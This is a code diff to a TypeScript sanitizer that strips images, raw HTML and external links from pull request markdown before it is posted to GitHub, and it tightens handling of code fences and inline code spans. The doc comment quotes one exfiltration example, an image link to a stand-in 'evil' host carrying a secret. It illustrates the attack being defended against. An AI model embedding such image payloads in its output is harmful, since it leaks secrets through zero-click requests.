@@ -6,8 +6,9 @@
  * embed `![](https://evil/?d=secret)` or `<img src=...>` (zero-click exfiltration via GitHub's Camo
  * proxy) or external links. This module strips all images, raw HTML media/link/active tags and
  * tags with URL/active attributes, non-allowlisted link reference definitions, and external links
- * and autolinks, while preserving closed fenced code blocks (including ```` ```suggestion ````),
- * inline code spans, and links to the same repository or Maple's own domains.
+ * and autolinks, while preserving closed, unindented fenced code blocks outside HTML blocks (including
+ * ```` ```suggestion ````) and links to the same repository or Maple's own domains. Inline code spans
+ * are sanitized like prose, since GitHub does not always parse them as code.
  */
 import { Array as Arr, Option, Schema, String as Str } from "effect"
 
@@ -147,6 +148,11 @@ interface Segment {
 
 const OPEN_FENCE = /^ {0,3}(`{3,}|~{3,})(.*)$/
 const CLOSE_FENCE = /^ {0,3}(`{3,}|~{3,})[ \t]*$/
+/** A line that could open an HTML block (also inside quotes or list items), which can swallow later fences. */
+const HTML_BLOCK_START = /^(?:[ \t]*>[ \t]?)*[ \t]*(?:(?:[-+*]|\d{1,9}[.)])[ \t]+)*</
+/** HTML blocks that run past blank lines (comments, CDATA, `<pre>`, ...): no later fence is trusted. */
+const HTML_RAW_BLOCK_START =
+	/^(?:[ \t]*>[ \t]?)*[ \t]*(?:(?:[-+*]|\d{1,9}[.)])[ \t]+)*<(?:[!?]|(?:script|pre|style|textarea)(?:[\s>]|$))/i
 
 /**
  * Splits markdown into closed fenced code blocks (kept verbatim) and non-fence text segments.
@@ -162,6 +168,9 @@ const splitFences = (
 	const segments: Array<Segment> = []
 	let textBuf: Array<string> = []
 	let unclosedFence: string | undefined
+	// Fences are only trusted where GitHub surely sees one: unindented, outside any HTML block.
+	let htmlUntilBlank = false
+	let htmlForever = false
 
 	const flushText = () => {
 		if (textBuf.length > 0) {
@@ -193,6 +202,12 @@ const splitFences = (
 					break
 				}
 			}
+			if (closeIdx !== -1 && (htmlUntilBlank || htmlForever || !/^[`~]/.test(line))) {
+				// GitHub may read these lines as HTML or list item content, so they are sanitized instead.
+				textBuf.push(...lines.slice(i, closeIdx + 1))
+				i = closeIdx + 1
+				continue
+			}
 			if (closeIdx !== -1) {
 				flushText()
 				segments.push({ kind: "fence", text: Arr.join(lines.slice(i, closeIdx + 1), "\n") })
@@ -206,6 +221,9 @@ const splitFences = (
 			segments.push({ kind: "text", text: Arr.join(lines.slice(i), "\n") })
 			break
 		}
+		if (Str.trim(line) === "") htmlUntilBlank = false
+		else if (HTML_RAW_BLOCK_START.test(line)) htmlForever = true
+		else if (HTML_BLOCK_START.test(line)) htmlUntilBlank = true
 		textBuf.push(line)
 		i += 1
 	}
@@ -607,13 +625,18 @@ const sanitizeInlinePass = (
 	while (i < text.length) {
 		const ch = text[i]
 
-		// 1. Inline code spans: preserved verbatim when matched within the same paragraph.
+		// 1. Inline code spans: contents are sanitized too (unchanged when harmless), since a table pipe,
+		// block start, HTML tag or comment can end a span GitHub never treats as code.
 		if (ch === "`") {
 			let ticks = 0
 			while (i + ticks < text.length && text[i + ticks] === "`") ticks += 1
 			const close = findInlineCodeClose(text, i + ticks, ticks)
 			if (close !== -1) {
-				out += Str.slice(i, close + ticks)(text)
+				const fence = Str.slice(i, i + ticks)(text)
+				const content = Str.slice(i + ticks, close)(text)
+				const clean = sanitizeInlinePass(content, allowlist, definedLabels)
+				// An emptied span is dropped: a bare run of backticks at a line start would open a fence.
+				if (clean !== "" || content === "") out += `${fence}${clean}${fence}`
 				i = close + ticks
 				continue
 			}
@@ -646,7 +669,8 @@ const sanitizeInlinePass = (
 						i = ref.closeIndex + 1
 						continue
 					}
-				} else if (definedLabels.has(normalizeLabel(label.content))) {
+				} else if (definedLabels.size > 0) {
+					// GitHub matches labels by Unicode case folding (`ẞ` = `SS`), so any kept definition counts.
 					i = afterLabel
 					continue
 				}
@@ -768,8 +792,8 @@ const sanitizeInlinePass = (
 /**
  * Sanitizes markdown before posting to GitHub: strips all images, raw HTML media/link/active tags
  * and tags carrying URL/active attributes, non-allowlisted link reference definitions, and external
- * links/autolinks. Preserves closed fenced code blocks (including `suggestion` blocks), inline code
- * spans, and links to `options.repositoryUrl` or `maple.dev` / `*.maple.dev`.
+ * links/autolinks. Preserves closed fenced code blocks GitHub surely parses as code (including
+ * `suggestion` blocks) and links to `options.repositoryUrl` or `maple.dev` / `*.maple.dev`.
  */
 export const sanitizePrMarkdown = (markdown: string, options: SanitizePrMarkdownOptions = {}): string => {
 	if (markdown === "") return markdown
